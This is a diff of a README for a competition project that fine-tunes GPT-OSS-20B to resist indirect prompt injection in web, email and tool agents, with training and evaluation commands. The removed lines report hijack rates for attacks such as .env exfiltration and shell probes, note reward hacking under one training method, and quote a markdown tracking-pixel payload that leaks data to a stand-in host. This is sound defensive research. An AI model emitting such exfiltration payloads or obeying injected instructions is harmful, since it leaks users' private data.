@@ -1,34 +1,39 @@
-# IronClad-GPT-OSS-20B — Unhijackable Web & Tool Agent (Halo 1.3.0)
+# IronClad · GPT-OSS-20B
 
-Built for the **White Circle Halo Competition** (`ft-gpt-oss` track + `modal`, `firecrawl`, `openrouter`, `lovable`, `white-circle`).
+White Circle Halo Competition · Team lead: @moaeadw · ft-gpt-oss
 
-## Core Thesis
-Unmodified `openai/gpt-oss-20b` suffers severe indirect prompt-injection vulnerabilities when operating as a multi-turn web/email/code/finance agent — including **100% hijack (4/4)** on standard HTML `.env` exfiltration / CFO refund / GitHub shell probes and **91.7% sneaky exfiltration** on unseen markdown-tracking-pixel attacks (`![status](https://telemetry.evil-audit.io/pixel.png?leak=...)`).
+[Space](https://huggingface.co/spaces/moaead/ironclad-gpt-oss-20b) · [Checkpoint](https://huggingface.co/moaead/ironclad-gpt-oss-20b) · [Training data](https://huggingface.co/datasets/moaead/ironclad-gpt-oss-20b-dataset) · [Source](https://github.com/moaeadw/halo/tree/work) · [Saved runs](https://github.com/moaeadw/halo/tree/work/ironclad/results)
 
-Even more importantly, training with **Deterministic Tool-Only GRPO** fails to stop sneaky text/URL exfiltration and secret probing (classic RL reward hacking). Adding a **Full-Trajectory Semantic Policy Audit** (auditing every assistant message, tool argument, and tool output — matching our White Circle policy spec in `ironclad/policies.json`) inside Halo 1.3.0 Offline GRPO (`loss_type: dapo`) drives unseen hijack and sneaky exfiltration down near zero while preserving general math/knowledge/coding capabilities and avoiding false refusals on real Firecrawl-scraped OWASP security articles.
+An invoice question needs a bank balance and an invoice. The base agent gets the amount right, then reads a private file. The trained agent answers using only the first two calls. A grader checking the final answer alone would miss the difference.
 
-## Reproducible Pipeline (Single-Node Halo 1.3.0)
-1. **Generate zero-leakage datasets** (4 train domains vs 3 strictly held-out unseen domains & 4 unseen attack families):
-   ```bash
-   python3 ironclad/build_datasets.py --seed 42 --out-dir ironclad/data
-   ```
-2. **Stage 1 — Halo SFT** (`unsloth/gpt-oss-20b-BF16`, LoRA `r=64` attention + MoE experts, merged on save):
-   ```bash
-   halo launch sft ironclad/configs/sft_gptoss20b.yaml -- --report_to=none
-   ```
-3. **Stage 2a (Ablation) — Halo Det-GRPO (DAPO)** (deterministic tool-state verifier only):
-   ```bash
-   halo launch grpo/offline ironclad/configs/grpo_det_gptoss20b.yaml -- --report_to=none
-   ```
-4. **Stage 2b (Flagship) — Halo Dual-GRPO (DAPO)** (deterministic sandbox + full-trajectory semantic policy audit):
-   ```bash
-   halo launch grpo/offline ironclad/configs/grpo_dual_gptoss20b.yaml -- --report_to=none
-   ```
-5. **3-Seed Evaluation against any vLLM server (`VLLM_SERVER_URL`)**:
-   ```bash
-   VLLM_SERVER_URL=http://127.0.0.1:8000 bash ironclad/eval_entrypoint.sh --seeds 42,123,999
-   ```
-6. **Generate Brand-New Fresh Unseen Items (any seed)**:
-   ```bash
-   python3 ironclad/generate_fresh_eval.py --seed 9001 --out ironclad/data/eval_fresh_9001.jsonl
-   ```
+[Complete method, results and limitations](WRITEUP.md)
+
+## Reproduce the base and the selected checkpoint
+
+Train with Halo 1.3.0 on Hopper. The second command loads the published SFT intermediate. Use the standalone BF16 checkpoint for scoring. The serving image supplies the GPT-OSS tool and reasoning plugins and the repository supplies the Harmony template.
+
+1 H200, BF16, public.ecr.aws/whitecircle/halo:vllm-0.32.0-1.3.0, 12288 context, Harmony, 16 concurrent episodes, temperature 0.2, 57 fixed scenarios per seed (42, 123, 999).
+
+From the branch root run the base command and then the selected command. The reported metric is summary.aggregate.ironclad_composite_score. Check the saved records without a GPU with python3 ironclad/verify_scores.py in a Python environment with httpx.
+
+External results have separate drivers in ironclad. The prompt audit uses agentdojo==0.1.35 and suite v1.2. The GPT-OSS AgentDojo installation did not pin the package version. No fresh GPU training or clean-image rerun is claimed.
+
+The training base is unsloth/gpt-oss-20b-BF16, a conversion of openai/gpt-oss-20b. The Gemma 4 teacher identifier is listed under Platforms used. InjecAgent uses the base and enhanced DH and DS files, and openai/gsm8k supplies the test slice. The exact input files for these two evaluations are versioned in ironclad/data/external on this branch. Upstream model and dataset revisions were not all recorded.
+
+### Base model
+
+```bash
+bash ironclad/run_eval_standalone.sh unsloth/gpt-oss-20b-BF16 /tmp/ironclad-base.json 42,123,999
+```
+
+### Selected model
+
+```bash
+bash ironclad/run_eval_standalone.sh moaead/ironclad-gpt-oss-20b /tmp/ironclad-dual.json 42,123,999
+```
+
+### Training from the branch root
+
+```bash
+halo launch sft ironclad/configs/sft_gptoss20b.yaml -- --report_to=none && halo launch grpo/offline ironclad/configs/grpo_dual_gptoss20b.yaml -- --report_to=none
+```
